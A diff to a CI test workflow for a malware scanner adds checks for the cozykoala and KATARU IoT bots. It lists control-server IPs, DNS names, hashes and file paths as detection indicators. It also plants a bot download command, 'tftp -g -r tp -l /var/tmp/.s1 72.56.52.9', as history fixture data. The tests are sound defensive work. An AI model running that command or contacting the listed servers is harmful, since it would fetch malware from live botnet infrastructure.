@@ -220,6 +220,96 @@ env:
     was mounted here from
     single word telnet
     Port 34942 is listening
+  # 1.7.0: the cozykoala bot's build for video recorders (hashes, seven names, servers, files, the word xiongmai) and the KATARU bot
+  # that the same script d.sh starts. Both systems, then Linux only, then Windows, then what look-alikes must not give.
+  NEW_CHECKS_170: |
+    zz-standin-170-cz-arm7 is the cozykoala bot, build for video recorders, ARM v7
+    zz-standin-170-cz-arm5 is the cozykoala bot, build for video recorders, ARM v5
+    zz-standin-170-kt-arm7 is the KATARU bot (akataru generation), ARM v7
+    zz-standin-170-kt-arm5 is the KATARU bot (akataru generation), ARM v5
+    zz-standin-170-d.sh is the script d.sh that starts the cozykoala and KATARU bots on a video recorder
+    points a malware server name at an address: 203.0.113.99 q4x9zt.cottoncandybox.ch
+    points a malware server name at an address: 203.0.113.99 q4x9zt.woofwoofimapuppy.st
+    points a malware server name at an address: 203.0.113.99 q4x9zt.catmeowcat.st
+    points a malware server name at an address: 203.0.113.99 q4x9zt.dogwofwof.st
+    points a malware server name at an address: 203.0.113.99 q4x9zt.ihatecats.ch
+    points a malware server name at an address: 203.0.113.99 q4x9zt.ihatekitty.com
+    points a malware server name at an address: 203.0.113.99 q4x9zt.makka.ax
+    cottoncandybox.ch is one of the seven names the cozykoala bot's build for video recorders asks
+    woofwoofimapuppy.st is one of the seven names the cozykoala bot's build for video recorders asks
+    catmeowcat.st is one of the seven names the cozykoala bot's build for video recorders asks
+    dogwofwof.st is one of the seven names the cozykoala bot's build for video recorders asks
+    ihatecats.ch is one of the seven names the cozykoala bot's build for video recorders asks
+    ihatekitty.com is one of the seven names the cozykoala bot's build for video recorders asks
+    makka.ax is one of the seven names the cozykoala bot's build for video recorders asks
+    points a malware server name at an address: 203.0.113.99 drisneycdn.com
+    drisneycdn.com is the name the KATARU bot (akataru generation) asks
+    /var/log/dnsmasq.log has 7 lines in which a device asks for one of the seven names of the cozykoala build for video recorders
+    /var/log/dnsmasq.log has 1 lines in which a device asks for drisneycdn.com
+    /opt/zeek/logs/current/dns.log names one of the seven names of the cozykoala build for video recorders in 1 lines, without a label
+    /var/log/suricata/eve.json shows 1 connections to 162.248.101.86, a control server of the cozykoala bot
+    /var/log/suricata/eve.json shows 1 connections to 162.248.101.93, a control server of the cozykoala bot
+    /var/log/suricata/eve.json shows 1 connections to 162.248.101.136, a control server of the cozykoala bot
+    /var/log/suricata/eve.json shows 1 connections to 107.150.98.56, a control server of the cozykoala bot
+    /var/log/suricata/eve.json shows 1 connections to 72.56.52.9, the KATARU bot's fixed server
+    /var/log/suricata/eve.json shows 1 connections to 151.244.111.16, an address the KATARU bot's name led to
+    /var/log/suricata/eve.json shows 1 connections to 31.57.225.121, an address the KATARU bot's name led to
+    /var/log/suricata/eve.json shows 1 connections to 38.134.148.245, an address the KATARU bot's name led to
+    /var/log/suricata/eve.json shows 1 connections to 82.27.100.199, an address the KATARU bot's name led to
+    /tmp/.rdiag exists. the KATARU bot
+    /tmp/.akataru-dead exists. the KATARU bot
+    KATARU's download command was run here
+  NEW_CHECKS_170_LINUX: |
+    /var/fff is a program, under a name the cozykoala bot
+    /var/fff2 exists. the cozykoala bot
+    /var/fff42 is a script, under a name the KATARU bot
+    /var/fff44 is a program, under a name the KATARU bot
+    runs /var/fff44, where the script d.sh puts the KATARU bot
+    was started with the single word xiongmai, and its file is named fff2
+    was started with the single word xiongmai, and its file is already deleted
+    shows a second sign of the cozykoala bot: it was started with the single word xiongmai
+    The abstract UNIX socket @systemd/notify-0123456789abcdef exists
+  NEW_CHECKS_170_WIN: |
+    zz-standin-170-cz-arm7 is the cozykoala bot, build for video recorders, ARM v7
+    zz-standin-170-cz-arm5 is the cozykoala bot, build for video recorders, ARM v5
+    zz-standin-170-kt-arm7 is the KATARU bot (akataru generation), ARM v7
+    zz-standin-170-kt-arm5 is the KATARU bot (akataru generation), ARM v5
+    zz-standin-170-d.sh is the script d.sh that starts the cozykoala and KATARU bots on a video recorder
+    hosts file: 203.0.113.99 q4x9zt.cottoncandybox.ch
+    hosts file: 203.0.113.99 q4x9zt.woofwoofimapuppy.st
+    hosts file: 203.0.113.99 q4x9zt.catmeowcat.st
+    hosts file: 203.0.113.99 q4x9zt.dogwofwof.st
+    hosts file: 203.0.113.99 q4x9zt.ihatecats.ch
+    hosts file: 203.0.113.99 q4x9zt.ihatekitty.com
+    hosts file: 203.0.113.99 q4x9zt.makka.ax
+    cottoncandybox.ch is one of the seven names the cozykoala bot's build for video recorders asks
+    woofwoofimapuppy.st is one of the seven names the cozykoala bot's build for video recorders asks
+    catmeowcat.st is one of the seven names the cozykoala bot's build for video recorders asks
+    dogwofwof.st is one of the seven names the cozykoala bot's build for video recorders asks
+    ihatecats.ch is one of the seven names the cozykoala bot's build for video recorders asks
+    ihatekitty.com is one of the seven names the cozykoala bot's build for video recorders asks
+    makka.ax is one of the seven names the cozykoala bot's build for video recorders asks
+    hosts file: 203.0.113.99 drisneycdn.com
+    drisneycdn.com is the name the KATARU bot (akataru generation) asks
+    dns.log has 7 lines in which a device asks for one of the seven names of the cozykoala build for video recorders
+    dns.log has 1 lines in which a device asks for drisneycdn.com
+    eve.json shows 1 connections to 162.248.101.86, a control server of the cozykoala bot
+    eve.json shows 1 connections to 162.248.101.93, a control server of the cozykoala bot
+    eve.json shows 1 connections to 162.248.101.136, a control server of the cozykoala bot
+    eve.json shows 1 connections to 107.150.98.56, a control server of the cozykoala bot
+    eve.json shows 1 connections to 72.56.52.9, the KATARU bot's fixed server
+    eve.json shows 1 connections to 151.244.111.16, an address the KATARU bot's name led to
+    eve.json shows 1 connections to 31.57.225.121, an address the KATARU bot's name led to
+    eve.json shows 1 connections to 38.134.148.245, an address the KATARU bot's name led to
+    eve.json shows 1 connections to 82.27.100.199, an address the KATARU bot's name led to
+  QUIET_170: |
+    build for video recorders
+    KATARU
+    akataru
+    /var/fff
+    single word xiongmai
+    @systemd/notify-
+    .rdiag
 jobs:
   windows:
     runs-on: windows-latest
@@ -838,6 +928,72 @@ jobs:
             if ($miss.Count) { Write-Host "Missing under ${ps}: $($miss -join ' | ')"; exit 1 }
           }
           exit 0
+      - name: 1.7.0 checks fire and ordinary traffic stays quiet, Windows PowerShell 5.1 and PowerShell 7
+        shell: powershell
+        run: |
+          # As in the Linux and macOS job: look-alikes first, then harmless stand-ins. Only log files, hosts lines and text files whose
+          # hash a stand-in Get-FileHash reports.
+          $sd = "C:\Program Files\Suricata\log"; $dn = "C:\Windows\System32\dns"
+          New-Item -ItemType Directory -Force off170, $sd, $dn | Out-Null
+          Get-Content off\indicators.tsv -Encoding UTF8 | Where-Object { $_ -notmatch "7d52f2f68433fedf|2fbb2b2cf0956715|1f61637b3c26d177|0d7279b2f8dbcba3|21458515465fa120|cottoncandybox\.ch|woofwoofimapuppy\.st|catmeowcat\.st|dogwofwof\.st|ihatecats\.ch|ihatekitty\.com|makka\.ax|drisneycdn\.com|162\.248\.101\.86|162\.248\.101\.93|162\.248\.101\.136|107\.150\.98\.56|72\.56\.52\.9|151\.244\.111\.16|31\.57\.225\.121|38\.134\.148\.245|82\.27\.100\.199" } | Set-Content off170\indicators.tsv -Encoding UTF8
+          Copy-Item off\addresses.txt off170\
+          $wrap = Join-Path (Get-Location) "off170\run.ps1"
+          Set-Content $wrap @'
+          Import-Module Microsoft.PowerShell.Utility
+          function Get-FileHash { param([string]$LiteralPath, [string]$Algorithm)
+            $h = "0" * 64
+            if ($LiteralPath -like "*zz-standin-170-cz-arm7") { $h = "7d52f2f68433fedfec87e5e9218f6552208670023cd271fecfb133e28607b46d" }
+            if ($LiteralPath -like "*zz-standin-170-cz-arm5") { $h = "2fbb2b2cf095671550d297df8706bc312060aed28587a8d9bdbad6fb1f893305" }
+            if ($LiteralPath -like "*zz-standin-170-kt-arm7") { $h = "1f61637b3c26d17717bb30997a8cba034185aac4b6749fbb3c68ef3d08e2374c" }
+            if ($LiteralPath -like "*zz-standin-170-kt-arm5") { $h = "0d7279b2f8dbcba36d6ecb386706db814ee947b9c31350f0c237049f313095f0" }
+            if ($LiteralPath -like "*zz-standin-170-d.sh") { $h = "21458515465fa1203bc6f5ae70ca1c4d5072ff509ba6bcf4426e71886f59b037" }
+            [pscustomobject]@{ Hash = $h.ToUpper() } }
+          . .\scanners\acidripp-scan.ps1 -Offline off170 -NoReport
+          '@
+          Set-Content "$sd\eve.json" @(
+            '{"event_type":"alert","src_ip":"192.0.2.9","dest_ip":"162.248.101.86","alert":{"signature":"answer to an inbound scan"}}',
+            '{"event_type":"flow","src_ip":"72.56.52.9","dest_ip":"192.0.2.9","dest_port":23}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"72.56.52.90","dest_port":443}',
+            '{"event_type":"dns","dns":{"rrname":"cottoncandybox.chat"}}',
+            '{"event_type":"dns","dns":{"rrname":"notdrisneycdn.com"}}')
+          Set-Content "$dn\dns.log" '12/24/2026 8:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] A (10)drisneycdn(7)company(0)'
+          Add-Content C:\Windows\System32\drivers\etc\hosts "`n0.0.0.0 cottoncandybox.ch"
+          $quiet = @($env:QUIET_170 -split "`n" | Where-Object { $_ })
+          foreach ($ps in "powershell", "pwsh") {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File $wrap
+            if (-not ($out -match "^== Summary ==$")) { Write-Host "The scan did not finish under $ps."; exit 1 }
+            $bad = @($quiet | Where-Object { $out -match [Regex]::Escape($_) })
+            if ($bad.Count) { Write-Host "Found on ordinary traffic under ${ps}: $($bad -join ' | ')"; exit 1 }
+          }
+          Add-Content "$sd\eve.json" @(
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.86","dest_port":6969}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.93","dest_port":6969}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.136","dest_port":6969}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"107.150.98.56","dest_port":6969}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"72.56.52.9","dest_port":443}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"151.244.111.16","dest_port":443}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"31.57.225.121","dest_port":443}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"38.134.148.245","dest_port":443}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"82.27.100.199","dest_port":443}')
+          Add-Content "$dn\dns.log" @(
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(14)cottoncandybox(2)ch(0)',
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(16)woofwoofimapuppy(2)st(0)',
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(10)catmeowcat(2)st(0)',
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(9)dogwofwof(2)st(0)',
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(9)ihatecats(2)ch(0)',
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(10)ihatekitty(3)com(0)',
+            '12/24/2026 9:00:00 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)q4x9zt(5)makka(2)ax(0)',
+            '12/24/2026 9:00:01 PM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] A (10)drisneycdn(3)com(0)')
+          foreach ($n in "cottoncandybox.ch", "woofwoofimapuppy.st", "catmeowcat.st", "dogwofwof.st", "ihatecats.ch", "ihatekitty.com", "makka.ax") { Add-Content C:\Windows\System32\drivers\etc\hosts "`n203.0.113.99 q4x9zt.$n" }
+          Add-Content C:\Windows\System32\drivers\etc\hosts "`n203.0.113.99 drisneycdn.com"
+          foreach ($n in "cz-arm7", "cz-arm5", "kt-arm7", "kt-arm5", "d.sh") { Set-Content (Join-Path $env:TEMP "zz-standin-170-$n") "stand-in, not malware" }
+          foreach ($ps in "powershell", "pwsh") {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File $wrap
+            $out | Where-Object { $_ -match "cozykoala|KATARU" }
+            $miss = @($env:NEW_CHECKS_170_WIN -split "`n" | Where-Object { $_ } | Where-Object { -not ($out -match [Regex]::Escape($_)) })
+            if ($miss.Count) { Write-Host "Missing under ${ps}: $($miss -join ' | ')"; exit 1 }
+          }
+          exit 0
   checksums:
     runs-on: ubuntu-latest
     steps:
@@ -894,7 +1050,7 @@ jobs:
       - name: Clean machine, no 1.4.0 finding
         run: |
           out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
-          printf '%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" "$NEW_CHECKS_155" "$NEW_CHECKS_155_LINUX" "$NEW_CHECKS_156" "$NEW_CHECKS_156_LINUX" "$QUIET_160" "$QUIET_161" | while IFS= read -r n; do
+          printf '%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" "$NEW_CHECKS_155" "$NEW_CHECKS_155_LINUX" "$NEW_CHECKS_156" "$NEW_CHECKS_156_LINUX" "$QUIET_160" "$QUIET_161" "$QUIET_170" | while IFS= read -r n; do
             [ -n "$n" ] || continue
             [ "$n" = "WARN  Process" ] && continue   # too general for a clean-machine check; the planted run needs it
             printf '%s' "$out" | grep -q -F -- "$n" && { echo "Found on a clean machine: $n"; exit 1; }
@@ -1469,6 +1625,98 @@ jobs:
           check "$out" sh
           if [ "$(uname)" = Linux ]; then
             out="$(sudo env PATH="$T:$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off161 --no-report)"
+            check "$out" busybox
+          fi
+      - name: 1.7.0 checks fire, and ordinary traffic stays quiet
+        run: |
+          # Look-alikes first, none may count; then harmless stand-ins: text files whose hash a stand-in sha256sum reports, log lines
+          # with documentation addresses, copies of bash and small Python listeners. Nothing malicious runs and nothing is contacted.
+          T="$RUNNER_TEMP/h170"; mkdir -p "$T" off170 "$T/cwd"
+          # The live list may or may not carry the new entries; the scanner's own must answer either way.
+          grep -v -E "7d52f2f68433fedf|2fbb2b2cf0956715|1f61637b3c26d177|0d7279b2f8dbcba3|21458515465fa120|cottoncandybox\.ch|woofwoofimapuppy\.st|catmeowcat\.st|dogwofwof\.st|ihatecats\.ch|ihatekitty\.com|makka\.ax|drisneycdn\.com|162\.248\.101\.86|162\.248\.101\.93|162\.248\.101\.136|107\.150\.98\.56|72\.56\.52\.9|151\.244\.111\.16|31\.57\.225\.121|38\.134\.148\.245|82\.27\.100\.199" off/indicators.tsv > off170/indicators.tsv; cp off/addresses.txt off170/
+          Z=/opt/zeek/logs/current; E=/var/log/suricata/eve.json
+          sudo mkdir -p "$Z" /var/log/suricata
+          sudo rm -f /var/fff /var/fff2 /var/fff42 /var/fff44 /tmp/.rdiag /tmp/.akataru-dead "$Z/dns.log"
+          cat > "$T/sha256sum" <<'EOF'
+          #!/bin/sh
+          for f in "$@"; do
+            case "$f" in
+              *zz-standin-170-cz-arm7) h=7d52f2f68433fedfec87e5e9218f6552208670023cd271fecfb133e28607b46d ;;
+              *zz-standin-170-cz-arm5) h=2fbb2b2cf095671550d297df8706bc312060aed28587a8d9bdbad6fb1f893305 ;;
+              *zz-standin-170-kt-arm7) h=1f61637b3c26d17717bb30997a8cba034185aac4b6749fbb3c68ef3d08e2374c ;;
+              *zz-standin-170-kt-arm5) h=0d7279b2f8dbcba36d6ecb386706db814ee947b9c31350f0c237049f313095f0 ;;
+              *zz-standin-170-d.sh) h=21458515465fa1203bc6f5ae70ca1c4d5072ff509ba6bcf4426e71886f59b037 ;;
+              *) h=0000000000000000000000000000000000000000000000000000000000000000 ;;
+            esac
+            echo "$h  $f"
+          done
+          EOF
+          chmod +x "$T/sha256sum"
+          sudo tee "$E" >/dev/null <<'EOF'
+          {"timestamp":"2026-12-24T20:00:00.000000+0000","event_type":"alert","src_ip":"192.0.2.9","dest_ip":"162.248.101.86","alert":{"signature":"answer to an inbound scan"}}
+          {"timestamp":"2026-12-24T20:00:01.000000+0000","event_type":"flow","src_ip":"72.56.52.9","dest_ip":"192.0.2.9","dest_port":23}
+          {"timestamp":"2026-12-24T20:00:02.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"72.56.52.90","dest_port":443}
+          EOF
+          printf '%s\n' "Dec 24 20:00:00 gw dnsmasq[7]: query[TXT] cottoncandybox.chat from 192.0.2.9" "Dec 24 20:00:01 gw dnsmasq[7]: query[TXT] ihatecats.christmas from 192.0.2.9" "Dec 24 20:00:02 gw dnsmasq[7]: query[TXT] a1.catmeowcat.store from 192.0.2.9" "Dec 24 20:00:03 gw dnsmasq[7]: query[TXT] makka.axis.example from 192.0.2.9" "Dec 24 20:00:04 gw dnsmasq[7]: query[TXT] notdrisneycdn.com from 192.0.2.9" "Dec 24 20:00:05 gw dnsmasq[7]: query[TXT] drisneycdn.company from 192.0.2.9" | sudo tee /var/log/dnsmasq.log >/dev/null
+          printf 'stand-in\n' > /tmp/fff; printf 'stand-in\n' | sudo tee /var/fff3 >/dev/null
+          printf 'grep xiongmai notes.txt\ntftp -g -r config.bin 192.0.2.7\n' >> "$HOME/.bash_history"
+          echo "0.0.0.0 cottoncandybox.ch drisneycdn.com" | sudo tee -a /etc/hosts >/dev/null
+          # a shell running a script that happens to be called xiongmai
+          printf 'sleep 300; :\n' > "$T/cwd/xiongmai"
+          if [ "$(uname)" = Linux ]; then (cd "$T/cwd" && exec bash xiongmai) & fi
+          sleep 1
+          out="$(sudo env PATH="$T:$PATH" sh scanners/acidripp-scan.sh --offline off170 --no-report)"
+          printf '%s\n' "$out" | grep -q -x '== Summary ==' || { echo "The scan did not finish."; exit 1; }
+          printf '%s\n' "$QUIET_170" | while IFS= read -r n; do
+            [ -n "$n" ] || continue
+            printf '%s' "$out" | grep -F -- "$n" && { echo "Found on ordinary traffic: $n"; exit 1; }
+            true
+          done
+          sudo tee -a "$E" >/dev/null <<'EOF'
+          {"timestamp":"2026-12-24T21:00:00.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.86","dest_port":6969}
+          {"timestamp":"2026-12-24T21:00:01.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.93","dest_port":6969}
+          {"timestamp":"2026-12-24T21:00:02.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"162.248.101.136","dest_port":6969}
+          {"timestamp":"2026-12-24T21:00:03.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"107.150.98.56","dest_port":6969}
+          {"timestamp":"2026-12-24T21:00:04.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"72.56.52.9","dest_port":443}
+          {"timestamp":"2026-12-24T21:00:05.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"151.244.111.16","dest_port":443}
+          {"timestamp":"2026-12-24T21:00:06.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"31.57.225.121","dest_port":443}
+          {"timestamp":"2026-12-24T21:00:07.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"38.134.148.245","dest_port":443}
+          {"timestamp":"2026-12-24T21:00:08.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"82.27.100.199","dest_port":443}
+          EOF
+          for n in cottoncandybox.ch woofwoofimapuppy.st catmeowcat.st dogwofwof.st ihatecats.ch ihatekitty.com makka.ax; do
+            echo "Dec 24 21:00:00 gw dnsmasq[7]: query[TXT] q4x9zt.$n from 192.0.2.9" | sudo tee -a /var/log/dnsmasq.log >/dev/null
+            echo "203.0.113.99 q4x9zt.$n" | sudo tee -a /etc/hosts >/dev/null
+          done
+          echo "Dec 24 21:00:01 gw dnsmasq[7]: query[A] drisneycdn.com from 192.0.2.9" | sudo tee -a /var/log/dnsmasq.log >/dev/null
+          echo "203.0.113.99 drisneycdn.com" | sudo tee -a /etc/hosts >/dev/null
+          printf '1787600900.0\tCaaaa5\t192.0.2.9\t51003\t192.0.2.53\t53\tudp\t1\t-\tmakka.ax\n' | sudo tee "$Z/dns.log" >/dev/null
+          for n in cz-arm7 cz-arm5 kt-arm7 kt-arm5 d.sh; do printf 'stand-in, not malware\n' > "/tmp/zz-standin-170-$n"; done
+          printf 'fetch\n' > /tmp/.rdiag; : > /tmp/.akataru-dead
+          echo 'tftp -g -r tp -l /var/tmp/.s1 72.56.52.9' >> "$HOME/.bash_history"
+          need="$NEW_CHECKS_170"
+          if [ "$(uname)" = Linux ]; then
+            hold='import socket,time
+          s=socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1); s.bind(("0.0.0.0", 34942)); s.listen(5)
+          u=socket.socket(socket.AF_UNIX, socket.SOCK_DGRAM); u.bind("\0systemd/notify-0123456789abcdef")
+          time.sleep(600)'
+            # The step before leaves its own holder of port 34942 running; this one needs the port for a program started with the word.
+            for p in $(sudo ss -H -ltnp | grep ':34942 ' | grep -oE 'pid=[0-9]+' | cut -d= -f2 | sort -u); do sudo sh -c "kill $p" || true; done; sleep 1
+            mkdir -p "$T/cwd3"; printf '%s\n' "$hold" > "$T/cwd3/xiongmai"
+            sudo cp /bin/bash /var/fff; sudo cp /bin/bash /var/fff44; sudo mkdir -p /srv/zz170; sudo chmod 777 /srv/zz170
+            cp "$(readlink -f "$(command -v python3)")" /srv/zz170/fff2; cp /bin/bash /srv/zz170/zz170gone
+            (cd "$T/cwd3" && exec /srv/zz170/fff2 xiongmai) & (cd "$T/cwd" && exec /srv/zz170/zz170gone xiongmai) &
+            (cd "$T/cwd" && exec /var/fff44 -c 'sleep 300; :') &
+            sleep 2; rm -f /srv/zz170/zz170gone
+            printf 'stand-in\n' | sudo tee /var/fff2 >/dev/null; printf '#!/bin/sh\necho stand-in, never run\n' | sudo tee /var/fff42 >/dev/null
+            need="$(printf '%s\n%s' "$NEW_CHECKS_170" "$NEW_CHECKS_170_LINUX")"
+          fi
+          sleep 2
+          check() { printf '%s\n' "$need" | while IFS= read -r n; do [ -n "$n" ] || continue; printf '%s' "$1" | grep -q -F -- "$n" || { echo "Missing ($2): $n"; exit 1; }; done; }
+          out="$(sudo env PATH="$T:$PATH" sh scanners/acidripp-scan.sh --offline off170 --no-report)"
+          printf '%s\n' "$out" | grep -E 'cozykoala|KATARU|xiongmai|34942|notify-' || true
+          check "$out" sh
+          if [ "$(uname)" = Linux ]; then
+            out="$(sudo env PATH="$T:$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off170 --no-report)"
             check "$out" busybox
           fi
       - name: Report file written
